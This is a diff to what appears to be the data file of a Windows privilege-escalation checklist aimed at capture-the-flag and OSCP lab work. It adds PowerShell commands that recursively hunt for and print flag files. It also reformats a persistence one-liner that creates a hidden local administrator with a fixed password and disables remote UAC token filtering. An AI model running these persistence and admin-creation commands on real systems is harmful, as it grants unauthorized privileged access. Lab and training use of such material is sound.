@@ -1140,13 +1140,26 @@ if(!(Get-PSDrive HKU -ErrorAction SilentlyContinue)){New-PSDrive -Name HKU -PSPr
         ]
     },
     {
-        chapter: "10. Payloads + quicksearch flags",
+        chapter: "10. Quick search flags, persistence",
         checks: [
+            {
+                title: "search for the file 'local.txt' and 'proof.txt'",
+                description: "",
+                code: `# 1. search for the files 'local.txt' and 'proof.txt' (Offsec)
+Get-ChildItem -Path C:\\ -Include "local.txt", "proof.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "\`n[+] $($_.FullName)"; type $_.FullName }
+
+# 2. search for the files 'user.txt' and 'root.txt' (HTB)
+Get-ChildItem -Path C:\\ -Include "user.txt", "root.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "\`n[+] $($_.FullName)"; type $_.FullName }
+`,
+                code_language: powershell,
+            },
             {
                 title: "create a new local admin user & disable remote UAC",
                 description: "create a new local admin user & disable remote UAC - 1 liner",
                 code: `# 1. create a new local admin user & disable remote UAC - 1 liner
-net user "tempUserG" "DiffPword951" /add ; net localgroup Administrators "tempUserG" /add ; reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f`,
+net user "tempUserG" "DiffPword951" /add
+net localgroup Administrators "tempUserG" /add
+reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f`,
                 code_language: powershell,
             },
             {
@@ -1222,17 +1235,7 @@ LPVOID lpReserved ) // Reserved
 
 ### - end DLL payload - ###`,
                 code_language: powershell,
-            },
-            {
-                title: "search for the file 'local.txt' and 'proof.txt'",
-                description: "",
-                code: `# 1. search for the files 'local.txt' and 'proof.txt'
-Get-ChildItem -Path C:\\ -Include "local.txt", "proof.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "\`n[+] $($_.FullName)"; type $_.FullName }
-
-# 2. OSCP manner (to be tested)
-Get-ChildItem -Path C:\\ -Include "local.txt", "proof.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "type $($_.FullName) && whoami && ipconfig" }`,
-                code_language: powershell,
-            },
+            }
         ]
     }
 ]
